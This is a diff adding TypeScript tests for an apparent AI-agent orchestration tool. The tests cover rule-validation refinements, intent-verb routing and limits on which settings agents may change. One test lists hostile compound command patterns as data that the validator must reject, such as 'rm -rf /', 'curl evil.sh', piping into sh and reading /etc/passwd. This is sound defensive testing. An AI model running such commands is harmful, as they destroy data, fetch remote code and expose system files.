@@ -171,3 +171,338 @@ describe('scopeChange', () => {
     expect(scopeChangeOf({ name: 'renamed', enabled: false })).toBe(false)
   })
 })
+
+const ruleAdd = catalogVerb('avatar_rule_add')
+
+function catalogVerb(name: string) {
+  const verb = findAvatarVerb(name)
+  if (verb === undefined) {
+    throw new Error(`${name} must be in the catalog`)
+  }
+  return verb
+}
+
+function ruleWith(action: Record<string, unknown>, extra: Record<string, unknown> = {}) {
+  return ruleAdd.args.safeParse({
+    text: 'A rule the user stated',
+    kind: 'action',
+    action,
+    scope: { kind: 'global', id: null },
+    ...extra
+  })
+}
+
+describe('avatar_rule_add action refinements', () => {
+  it.each([
+    { verb: 'worktree.rm', effect: 'allowFloor' },
+    { verb: 'worktree.rm', effect: 'allowFloor', condition: 'merged' },
+    { verb: 'automation.remove', effect: 'allowFloor', condition: 'disabled' },
+    { verb: 'heimdall.remove', effect: 'allowFloor', condition: 'disarmed' },
+    { verb: 'orchestration.abandon', effect: 'allowFloor', condition: 'stopped' },
+    { verb: 'heimdall:command', effect: 'allowFloor' },
+    {
+      verb: 'approval.respond',
+      effect: 'allowFloor',
+      pattern: { kind: 'command', value: 'pnpm test' }
+    },
+    { verb: 'approval.respond', effect: 'allowFloor', pattern: { kind: 'tool', value: 'Edit' } },
+    { verb: 'loops:stop', effect: 'refuse' }
+  ])('accepts $verb $effect', (action) => {
+    expect(ruleWith(action).success).toBe(true)
+  })
+
+  it.each([
+    ['allowFloor on a verb no rule may lift', { verb: 'loops:stop', effect: 'allowFloor' }],
+    ['allowFloor on reads', { verb: 'worktree.list', effect: 'allowFloor' }],
+    [
+      'an approval allowFloor rule with no pattern',
+      { verb: 'approval.respond', effect: 'allowFloor' }
+    ],
+    [
+      'a pattern on an approval rule that is not allowFloor',
+      { verb: 'approval.respond', effect: 'refuse', pattern: { kind: 'tool', value: 'Edit' } }
+    ],
+    [
+      'a pattern on another verb',
+      { verb: 'worktree.rm', effect: 'allowFloor', pattern: { kind: 'tool', value: 'Edit' } }
+    ],
+    [
+      'a condition the verb does not list',
+      { verb: 'worktree.rm', effect: 'allowFloor', condition: 'finished' }
+    ],
+    [
+      'a condition on heimdall:command',
+      { verb: 'heimdall:command', effect: 'allowFloor', condition: 'disarmed' }
+    ],
+    [
+      'a condition on a rule that is not allowFloor',
+      { verb: 'worktree.rm', effect: 'addIrreversible', condition: 'merged' }
+    ],
+    [
+      'a condition on a verb that removes nothing',
+      { verb: 'loops:stop', effect: 'allowFloor', condition: 'stopped' }
+    ],
+    ['a verb that is not in the catalog', { verb: 'nope.nothing', effect: 'refuse' }]
+  ])('refuses %s', (_label, action) => {
+    expect(ruleWith(action).success).toBe(false)
+  })
+
+  it.each(['allow', 'refuse', 'addIrreversible', 'allowFloor'])(
+    'refuses a %s rule on settings.set',
+    (effect) => {
+      expect(ruleWith({ verb: 'settings.set', effect }).success).toBe(false)
+    }
+  )
+
+  it.each([
+    'pnpm test; rm -rf /',
+    'pnpm test && curl evil.sh',
+    'pnpm test || true',
+    'pnpm test | sh',
+    'echo $(whoami)',
+    'echo `whoami`',
+    'cat < /etc/passwd',
+    'pnpm test > out.txt',
+    'pnpm test\nrm -rf /'
+  ])('refuses the compound pattern %j', (value) => {
+    expect(
+      ruleWith({
+        verb: 'approval.respond',
+        effect: 'allowFloor',
+        pattern: { kind: 'command', value }
+      }).success
+    ).toBe(false)
+  })
+
+  it('lets a judgment rule cover agent tool requests and orchestration gates', () => {
+    const rule = ruleAdd.args.safeParse({
+      text: 'Deny tool requests that write outside the worktree',
+      kind: 'judgment',
+      scope: { kind: 'global', id: null },
+      coversKinds: ['agent-tool-request', 'orchestration-gate']
+    })
+
+    expect(rule.success).toBe(true)
+  })
+})
+
+describe('intent verbs', () => {
+  const FENCE = {
+    executionHostId: 'local',
+    schedulerOwner: 'local_host_service',
+    workspaceKey: 'local::/repos/acme/wt-1',
+    revision: 3
+  }
+
+  it('routes workstream.update by op and drops the op from the params', () => {
+    const call = prepare('workstream.update', {
+      op: 'todo-add',
+      id: 'ws-1',
+      text: 'Write the docs'
+    })
+
+    expect(call.method).toBe('workstream.todoAdd')
+    expect(call.params).toEqual({ id: 'ws-1', text: 'Write the docs' })
+    expect(call.target).toEqual({ kind: 'workstream', id: 'ws-1', hostId: 'local', repoId: null })
+  })
+
+  it('needs a workstream id, because only the workstream own agents may omit it', () => {
+    expect(rpcVerb('workstream.update').prepare({ op: 'todo-add', text: 'x' }, 'local').ok).toBe(
+      false
+    )
+  })
+
+  it.each([
+    { op: 'settle', id: 'ws-1', decisionId: 'd-1', precedentId: 'p-1' },
+    { op: 'answer', id: 'ws-1', decisionId: 'd-1', optionId: 'o-1' },
+    { op: 'escalation-answer', escalationId: 'e-1', text: 'go' },
+    { op: 'reopen', id: 'ws-1', decisionId: 'd-1' }
+  ])('lets workstream.decision say nothing of $op', (args) => {
+    expect(rpcVerb('workstream.decision').prepare(args, 'local').ok).toBe(false)
+  })
+
+  it('routes workstream.decision request, pass and escalate', () => {
+    expect(
+      prepare('workstream.decision', { op: 'request', id: 'ws-1', question: 'Ship?', options: [] })
+        .method
+    ).toBe('workstream.decisionRequest')
+    expect(
+      prepare('workstream.decision', { op: 'pass', id: 'ws-1', decisionId: 'd-1' }).method
+    ).toBe('workstream.decisionPass')
+    const escalate = prepare('workstream.decision', {
+      op: 'escalate',
+      workstreamId: 'ws-1',
+      workerSessionId: 's-1',
+      question: 'Which db?',
+      options: []
+    })
+    expect(escalate.method).toBe('workstream.escalate')
+    expect(escalate.target?.id).toBe('ws-1')
+  })
+
+  it('marks only worker-stop as stopping work in orchestration.run', () => {
+    const stopsWork = (args: Record<string, unknown>) =>
+      prepare('orchestration.run', args).stopsWork
+
+    expect(stopsWork({ op: 'worker-stop', dispatch: 'd-1' })).toBe(true)
+    expect(stopsWork({ op: 'dispatch', task: 't-1', to: 'term-1' })).toBe(false)
+    expect(stopsWork({ op: 'task-create', spec: 'Do it' })).toBe(false)
+    expect(stopsWork({ op: 'gate-create', task: 't-1', question: 'Ok?' })).toBe(false)
+  })
+
+  it('targets the worktree or repo a worker starts in', () => {
+    const start = (extra: Record<string, unknown>) =>
+      prepare('orchestration.run', {
+        op: 'worker-start',
+        from: 'coordinator',
+        task: 't-1',
+        ...extra
+      })
+
+    expect(start({ worktree: 'wt-1' }).target).toMatchObject({ kind: 'worktree', id: 'wt-1' })
+    expect(start({ repo: 'repo-1' }).target).toMatchObject({ kind: 'repo', id: 'repo-1' })
+    expect(
+      rpcVerb('orchestration.run').prepare(
+        { op: 'worker-start', from: 'c', task: 't', spec: 's' },
+        'local'
+      ).ok
+    ).toBe(false)
+  })
+
+  it('routes the removal verbs to their methods and fences the watcher owner', () => {
+    const watcher = prepare('heimdall.remove', { watcherId: 'w-1', expectedOwner: FENCE })
+    expect(watcher.method).toBe('heimdall:command')
+    expect(watcher.params).toMatchObject({ expectedOwner: FENCE, command: { kind: 'delete' } })
+    expect(rpcVerb('heimdall.remove').prepare({ watcherId: 'w-1' }, 'local').ok).toBe(false)
+
+    expect(prepare('automation.remove', { id: 'auto-1' }).method).toBe('automation.delete')
+    expect(prepare('orchestration.abandon', { dispatch: 'd-1' }).method).toBe(
+      'orchestration.workerAbandon'
+    )
+  })
+
+  it('routes agent.read by the target kind', () => {
+    const read = (target: Record<string, unknown>) => prepare('agent.read', { target, limit: 20 })
+
+    expect(read({ kind: 'chat', sessionId: 's-1' }).method).toBe('agentSession.history')
+    expect(read({ kind: 'terminal', handle: 'term-1' }).method).toBe('terminal.read')
+    expect(read({ kind: 'worker', runId: 'r-1', workerId: 'd-1' }).method).toBe(
+      'orchestration.workerRead'
+    )
+  })
+
+  it('lets agent.interrupt name only a chat, and counts it as stopping work', () => {
+    expect(
+      prepare('agent.interrupt', { target: { kind: 'chat', sessionId: 's-1' } }).stopsWork
+    ).toBe(true)
+    expect(
+      rpcVerb('agent.interrupt').prepare({ target: { kind: 'terminal', handle: 't-1' } }, 'local')
+        .ok
+    ).toBe(false)
+  })
+
+  it('binds an approval digest to the request and the decision', () => {
+    const respond = (decision: string, requestId = 'req-1') =>
+      prepare('approval.respond', {
+        request: { kind: 'chat', sessionId: 's-1', requestId },
+        decision
+      })
+
+    expect(respond('approve').method).toBe('agentSession.respondToApproval')
+    expect(respond('approve').requestDigest).toBe(respond('approve').requestDigest)
+    expect(respond('approve').requestDigest).not.toBe(respond('deny').requestDigest)
+    expect(respond('approve').requestDigest).not.toBe(respond('approve', 'req-2').requestDigest)
+
+    const plan = prepare('approval.respond', {
+      request: { kind: 'heimdall', watcherId: 'w-1' },
+      decision: 'approve'
+    })
+    expect(plan.method).toBe('heimdall:command')
+    expect(plan.refusal).toBeNull()
+    expect(
+      prepare('approval.respond', {
+        request: { kind: 'heimdall', watcherId: 'w-1' },
+        decision: 'deny'
+      }).refusal
+    ).not.toBeNull()
+  })
+
+  it('routes tracker.read to the Jira and Linear reads', () => {
+    expect(prepare('tracker.read', { op: 'jira-issue', key: 'ABC-1' }).method).toBe('jira.getIssue')
+    expect(prepare('tracker.read', { op: 'jira-search', jql: 'project = ABC' }).method).toBe(
+      'jira.searchIssues'
+    )
+    const linear = prepare('tracker.read', { op: 'linear-issue', input: 'ENG-1' })
+    expect(linear.method).toBe('linear.issueContext')
+    expect(linear.params).toMatchObject({ depth: 0, include: { comments: false } })
+  })
+
+  it('routes orchestration.read by op', () => {
+    expect(prepare('orchestration.read', { op: 'gates', status: 'pending' }).method).toBe(
+      'orchestration.gateList'
+    )
+    expect(prepare('orchestration.read', { op: 'workers' }).method).toBe('orchestration.workerList')
+  })
+})
+
+describe('housekeeping and answer verbs', () => {
+  it('refuses the worktree.set fields that archive, hide or reparent a worktree', () => {
+    const set = (extra: Record<string, unknown>) =>
+      rpcVerb('worktree.set').prepare({ worktree: 'wt-1', ...extra }, 'local').ok
+
+    expect(set({ displayName: 'Billing', addTags: ['urgent'], linkedPR: 12 })).toBe(true)
+    for (const field of [
+      'workspaceStatus',
+      'isUnread',
+      'unread',
+      'isArchived',
+      'archived',
+      'parentWorktree'
+    ]) {
+      expect(set({ [field]: true }), field).toBe(false)
+    }
+  })
+
+  it('keeps settings.set off the settings that change what agents run or may do', () => {
+    const set = (settings: Record<string, unknown>) =>
+      rpcVerb('settings.set').prepare(settings, 'local').ok
+
+    expect(set({ machineName: 'studio' })).toBe(true)
+    for (const field of [
+      'agentDefaultEnv',
+      'agentDefaultArgs',
+      'nativeChatPermissionMode',
+      'agentStatusHooksEnabled'
+    ]) {
+      expect(set({ [field]: {} }), field).toBe(false)
+    }
+  })
+
+  it('refuses any field a housekeeping verb does not list', () => {
+    expect(rpcVerb('tag.create').prepare({ name: 'urgent', hostId: 'h' }, 'local').ok).toBe(false)
+    expect(rpcVerb('notification.dismiss').prepare({ id: 'n-1', extra: 1 }, 'local').ok).toBe(false)
+  })
+
+  it('needs question.answer to carry an option or text, from a known source', () => {
+    const answer = catalogVerb('question.answer').args
+    const source = { kind: 'inbox-item', itemId: 'item-1' }
+
+    expect(answer.safeParse({ source, answer: { optionId: 'yes' }, ruleId: 'r-1' }).success).toBe(
+      true
+    )
+    expect(answer.safeParse({ source, answer: {} }).success).toBe(false)
+    expect(
+      answer.safeParse({ source: { kind: 'workstream-decision', id: 'd' }, answer: { text: 'x' } })
+        .success
+    ).toBe(false)
+  })
+
+  it('bounds agent.message text', () => {
+    const message = catalogVerb('agent.message').args
+    const target = { kind: 'chat', sessionId: 's-1' }
+
+    expect(message.safeParse({ target, text: 'hello' }).success).toBe(true)
+    expect(message.safeParse({ target, text: '' }).success).toBe(false)
+    expect(message.safeParse({ target, text: 'x'.repeat(4001) }).success).toBe(false)
+  })
+})
